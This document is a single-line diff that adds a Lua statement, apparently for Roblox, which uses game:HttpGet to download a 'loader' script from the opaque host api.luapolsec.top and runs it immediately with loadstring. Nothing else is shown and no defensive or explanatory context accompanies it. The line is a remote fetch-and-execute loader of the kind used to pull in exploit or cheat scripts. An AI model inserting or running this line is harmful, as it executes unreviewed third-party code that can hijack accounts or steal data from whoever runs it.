@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.luapolsec.top/files/v4/loaders/6f4338dbeef84378b69a5014b3f294e2.lua"))()
